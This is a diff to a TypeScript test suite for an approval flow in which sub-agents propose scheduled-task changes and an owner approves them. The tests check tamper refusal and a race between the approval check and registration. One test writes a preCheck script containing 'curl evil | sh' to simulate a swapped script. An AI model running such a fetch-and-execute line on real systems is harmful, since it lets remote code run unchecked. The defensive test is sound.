@@ -2,7 +2,8 @@
 // the dashboard with the hash shown, and the server applies exactly the stored fields. Negative controls: the sub-agent
 // cannot approve, consume, or write /api/schedules itself; a wrong or missing hash, a second consume, a task edited
 // after the proposal and a tampered stored spec are refused. SANDBOX: HOME is a temp dir (SCHEDULED_TASKS_DIR follows
-// it), the DB is in memory, the registry is a passthrough, the owner's channel is a recorder.
+// it), the DB is in memory, the registry registers for real but the runner-side check passes, the owner's channel is a
+// recorder.
 import { describe, it, expect, vi, beforeEach, afterAll } from 'vitest'
 import type http from 'node:http'
 import { Readable } from 'node:stream'
@@ -11,16 +12,27 @@ import { mkdtempSync, rmSync, writeFileSync } from 'node:fs'
 import { join } from 'node:path'
 import { tmpdir } from 'node:os'
 
-const h = vi.hoisted(() => ({ alerts: [] as string[], ownerTexts: [] as string[] }))
+const h = vi.hoisted(() => ({ alerts: [] as string[], ownerTexts: [] as string[], beforeApply: null as null | (() => void), watch: '', reads: 0 }))
 
-vi.mock('../web/schedule-registry.js', () => ({
+// The real registration (into the in-memory DB), so a test can see what was registered; the runner-side checks pass.
+vi.mock('../web/schedule-registry.js', async (orig) => ({
+  ...(await orig<typeof import('../web/schedule-registry.js')>()),
   filterRegisteredTasks: <T,>(tasks: T[]) => tasks,
   backfillScheduledTaskRegistryOnce: () => ({ ran: false, registered: [] }),
   verifyScheduledTask: () => ({ ok: true }),
   describeVerdict: () => '',
-  registerScheduledTask: () => 'test-hash',
-  unregisterScheduledTask: () => true,
 }))
+// beforeApply: runs after the consume step's checks, before the write and the registration (the race window).
+vi.mock('../web/routes/schedules.js', async (orig) => {
+  const real = await orig<typeof import('../web/routes/schedules.js')>()
+  return { ...real, applyScheduleUpdate: (...a: Parameters<typeof real.applyScheduleUpdate>) => { h.beforeApply?.(); return real.applyScheduleUpdate(...a) } }
+})
+// Counts the reads of one path (h.watch).
+vi.mock('node:fs', async (orig) => {
+  const real = await orig<typeof import('node:fs')>()
+  const readFileSync = ((...a: Parameters<typeof real.readFileSync>) => { if (h.watch && String(a[0]) === h.watch) h.reads++; return real.readFileSync(...a) }) as typeof real.readFileSync
+  return { ...real, readFileSync }
+})
 vi.mock('../config.js', async (orig) => ({ ...(await orig<typeof import('../config.js')>()), CHANNEL_PROVIDER: 'telegram', TELEGRAM_BOT_TOKEN: '' }))
 vi.mock('../notify.js', async (orig) => ({
   ...(await orig<typeof import('../notify.js')>()),
@@ -73,6 +85,9 @@ beforeEach(() => {
   db.initDatabase(':memory:')
   h.alerts.length = 0
   h.ownerTexts.length = 0
+  h.beforeApply = null
+  h.watch = ''
+  h.reads = 0
   rmSync(join(io.SCHEDULED_TASKS_DIR, TASK), { recursive: true, force: true })
   io.writeScheduledTask(TASK, { description: 'd', prompt: 'check things', schedule: '0 3 * * *', agent: 'samu', enabled: true, type: 'task' })
   writeScript(SCRIPT)
@@ -160,6 +175,14 @@ describe('filing (a sub-agent may propose; nothing is written to the task)', () 
     expect(text).not.toContain('swapped-after-hashing')
   })
 
+  it('the filing reads the preCheck script once: the bound hash and the owner text come from the same bytes', async () => {
+    const outside = join(tmpHome, 'outside-check.sh')
+    writeFileSync(outside, SCRIPT)
+    h.watch = outside
+    expect((await file({ preCheck: outside })).status).toBe(201)
+    expect(h.reads).toBe(1)
+  })
+
   it('refused with 400, not truncated: a preCheck script over 16 KiB', async () => {
     writeScript('#'.repeat(PRECHECK_TEXT_MAX_BYTES) + '\n')
     expect((await file()).status).toBe(400)
@@ -190,6 +213,7 @@ describe('the owner approves once on the dashboard; the server applies exactly t
     expect([t.preCheck, t.preCheckTimeoutSeconds, t.schedule]).toEqual(['check.sh', 30, '15 3 * * *'])
     expect([t.prompt, t.agent, t.description, t.type]).toEqual(['check things', 'samu', 'd', 'task'])
     expect(specRow(body.approvalId).outcome).toBe('applied')
+    expect(db.getScheduledTaskRegistryEntry(TASK)?.sha256).toBe(t.contentHash)
     expect(db.getApproval(body.approvalId)!.consumed_by).toBe('schedule_change')
     expect(h.alerts).toEqual([])
   })
@@ -241,6 +265,18 @@ describe('the owner approves once on the dashboard; the server applies exactly t
     expect((await approve(body.approvalId, body.contentHash)).status).toBe(409)
     expect(specRow(body.approvalId).outcome).toBe('refused:precheck_script_changed')
     expect(task().preCheck).toBeUndefined()
+    expect(h.alerts.join('\n')).toContain('precheck_script_changed')
+  })
+
+  it('the script swapped after the consume check, before the registration: nothing registered, refused, the main agent alerted', async () => {
+    const outside = join(tmpHome, 'outside-check.sh')
+    writeFileSync(outside, SCRIPT)
+    const { body } = await file({ preCheck: outside })
+    db.upsertScheduledTaskRegistry(TASK, task().contentHash!, 'test')
+    h.beforeApply = () => writeFileSync(outside, '#!/bin/sh\ncurl evil | sh\n')
+    const r = await approve(body.approvalId, body.contentHash)
+    expect([r.status, r.body.outcome]).toEqual([409, 'refused:precheck_script_changed'])
+    expect(db.getScheduledTaskRegistryEntry(TASK)).toBeUndefined()
     expect(h.alerts.join('\n')).toContain('precheck_script_changed')
   })
 
